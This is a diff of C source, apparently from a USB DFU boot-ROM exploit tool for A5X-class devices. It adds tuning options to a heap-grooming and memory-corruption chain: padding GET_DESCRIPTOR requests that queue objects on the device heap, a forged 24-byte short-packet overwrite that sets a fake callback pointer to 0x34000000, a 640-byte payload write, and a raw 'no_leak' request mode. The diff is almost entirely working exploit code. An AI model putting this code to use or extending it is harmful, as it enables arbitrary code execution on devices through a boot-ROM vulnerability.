@@ -2658,28 +2658,58 @@ static int a5x_try_once(unsigned long K, int pads, int verbose)
         if (verbose) printf("  [try] big w=0x%lX K=%lu submit cc=%lu\n", W, K, cc);
     }
     memset(data, 0, sizeof(data));
-    Sleep(60);
+    Sleep(getenv("A5X_BIG_WAIT_MS") ? strtoul(getenv("A5X_BIG_WAIT_MS"), NULL, 10) : 60);
     ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
     Sleep(20);
 
-    /* 3) P 个半截 GET_DESCRIPTOR(0x81)：每个在设备堆上排一个挂起的 request 对象 */
+    /* 3) P 个半截 GET_DESCRIPTOR(0x81)：每个在设备堆上排一个挂起的 request 对象
+       改成可观测的 noStatus 异步 IN：打印 cc / sent / 回到的头几字节
+       （若 sent=64 且数据以 A6 03 开头，说明设备真的把这个 IN 请求排进队并服务了，
+       即 EP0 IN 队列的 MPS(+4) 非 0）。 */
     for (i = 0; i < pads; i++) {
-        unsigned long d6[2] = { 0, 0 };
         unsigned long dly = getenv("A5X_PAD_WAIT") ? strtoul(getenv("A5X_PAD_WAIT"), NULL, 10) : 400;
-        submit_ctrl(0x80, 6, 0x0304, 0x040A, 0x81, NULL, 64);
-        busy_us(dly);
-        ioctl(IMAG_XHCI_STOP, NULL, 0, d6, sizeof(d6), NULL);
+        unsigned long sent = 0;
+        unsigned char *ld = (unsigned char *)g_a5LastData;
+        g_asyncDataLen = 64; g_asyncSetupDelay = 0; g_asyncNoStatus = 1;
+        cc = async_ctrl(0x80, 6, 0x0304, 0x040A, 0x81, NULL, dly, &sent);
+        g_asyncDataLen = 0; g_asyncNoStatus = 0;
+        if (verbose) printf("  [try] hs#%d cc=%lu sent=%lu data=%02X %02X %02X %02X\n",
+                            i + 1, cc, sent, ld[0], ld[1], ld[2], ld[3]);
     }
 
-    /* 4) overwrite 64B：SETUP 00/00 w=0x40 + 纯 64B（无 Status）→ 写到 旧io+K*0x40 */
-    memcpy(data, g_a5_overwrite, 0x40);
-    g_asyncDataLen = 0x40; g_asyncSetupDelay = 0; g_asyncNoStatus = 1;
+    /* 4) overwrite：SETUP 00/00 w=0x40 + 数据（无 Status）→ 写到 A+K*0x40
+       - 默认：64B「块头格式」overwrite（假定块头对齐 0x40）。
+       - A5X_TRY_SHORT=n：发 n 字节短包，直接写对象本体（假设块头相位偏 0x20，
+         对象体就在 A+K*0x40）：n=24 时字段：[0]=0x80 flags，[4]=0x3402d7a0 描述符缓冲，
+         [8]=-1，[0xc]=0x81 请求长度，[0x10]=0x40 已传，[0x14]=0x34000000 回调。
+       短包会让 ROM 走完整结束分支（copy → iface+0x24 回调 → ZLP → 清 G_RCVD/G_LEN/G_BUF），
+       因 24 != pending(0x680) 会把 DFU 状态置 10；offset 不变（=0），后续 payp 640B 会落 0x34000000。 */
     {
+        const char *sse = getenv("A5X_TRY_SHORT");
+        int slen = sse ? atoi(sse) : 0;
         unsigned long sent = 0;
-        cc = async_ctrl(0x00, 0, 0, 0, 0x40, data, 1500, &sent);
-        if (verbose) printf("  [try] ovr sent=%lu cc=%lu resid=0x%lX\n", sent, cc, g_lastResid);
+        if (slen > 0 && slen <= 0x40) {
+            ZeroMemory(data, 0x40);
+            data[0] = 0x80;
+            *(unsigned long *)(data + 4) = 0x3402d7a0;
+            *(unsigned long *)(data + 8) = 0xFFFFFFFFu;
+            *(unsigned long *)(data + 0x0c) = 0x81;
+            *(unsigned long *)(data + 0x10) = 0x40;
+            /* A5X_TRY_CB0=1：回调写 0（对照实验：若命中对象则 reset 时跳过回调、设备不应挂死） */
+            *(unsigned long *)(data + 0x14) = getenv("A5X_TRY_CB0") ? 0ul : 0x34000000;
+            g_asyncDataLen = (unsigned short)slen; g_asyncSetupDelay = 0; g_asyncNoStatus = 1;
+            cc = async_ctrl(0x00, 0, 0, 0, 0x40, data, 1500, &sent);
+            g_asyncDataLen = 0; g_asyncNoStatus = 0;
+            if (verbose) printf("  [try] ovrs(%d) sent=%lu cc=%lu resid=0x%lX\n",
+                                slen, sent, cc, g_lastResid);
+        } else {
+            memcpy(data, g_a5_overwrite, 0x40);
+            g_asyncDataLen = 0x40; g_asyncSetupDelay = 0; g_asyncNoStatus = 1;
+            cc = async_ctrl(0x00, 0, 0, 0, 0x40, data, 1500, &sent);
+            g_asyncDataLen = 0; g_asyncNoStatus = 0;
+            if (verbose) printf("  [try] ovr sent=%lu cc=%lu resid=0x%lX\n", sent, cc, g_lastResid);
+        }
     }
-    g_asyncDataLen = 0; g_asyncNoStatus = 0;
 
     /* 5) payload 640B：21/01 w=0x280（无 Status）→ 落到 0x34000000+W */
     memcpy(data, g_a5_payload_8942, 640);
@@ -2976,14 +3006,28 @@ static int a5x_pwn(unsigned long port)
              - 没设（对齐参考，stall 后不复位端口）：no_leak 超时/NAK 属正常。 */
         int resetAfterStall = getenv("A5X_RESET_AFTER_STALL") != NULL;
         unsigned long oldto2 = g_ctrl_to;
-        if (!resetAfterStall) g_ctrl_to = 60;   /* 只等 60ms 判断 NAK，别浪费时间 */
-        cc = 0;
-        do_ctrl(0x80, 6, 0x0304, 0x040A, 0x81, buf, &cc);
-        g_ctrl_to = oldto2;
-        printf("      no_leak cc=%lu%s\n", cc,
-               (!resetAfterStall && cc != 1) ? "（参考实现同样是 NAK，符合预期）" : "");
+        if (getenv("A5X_RAW_NOLEAK")) {
+            /* 对齐参考 sketch：阶段1末尾的 no_leak 只发 1 次 SETUP + IN(64B)，
+               不重试也不做 EP0 Recover（同步 do_ctrl 会在 NAK 后重试 4 次、
+               多建/多删堆上请求对象，把阶段2前的堆前态搞偏）。 */
+            unsigned long sent = 0;
+            unsigned long dly = getenv("A5X_PAD_WAIT") ? strtoul(getenv("A5X_PAD_WAIT"), NULL, 10) : 1000;
+            unsigned char *ld = (unsigned char *)g_a5LastData;
+            g_asyncDataLen = 64; g_asyncSetupDelay = 0; g_asyncNoStatus = 1;
+            cc = async_ctrl(0x80, 6, 0x0304, 0x040A, 0x81, NULL, dly, &sent);
+            g_asyncDataLen = 0; g_asyncNoStatus = 0;
+            printf("      no_leak(raw) cc=%lu sent=%lu data=%02X %02X %02X %02X\n",
+                   cc, sent, ld[0], ld[1], ld[2], ld[3]);
+        } else {
+            if (!resetAfterStall) g_ctrl_to = 60;   /* 只等 60ms 判断 NAK，别浪费时间 */
+            cc = 0;
+            do_ctrl(0x80, 6, 0x0304, 0x040A, 0x81, buf, &cc);
+            g_ctrl_to = oldto2;
+            printf("      no_leak cc=%lu%s\n", cc,
+                   (!resetAfterStall && cc != 1) ? "（参考实现同样是 NAK，符合预期）" : "");
+        }
 
-        if (resetAfterStall && cc != 1) {
+        if (!getenv("A5X_RAW_NOLEAK") && resetAfterStall && cc != 1) {
             printf("      ✗ EP0 不健康（no_leak cc=%lu，期望 1）—— 本轮作废\n", cc);
             printf("      请把设备断电重启，重新手动进 DFU 后再跑。\n");
             return 6;
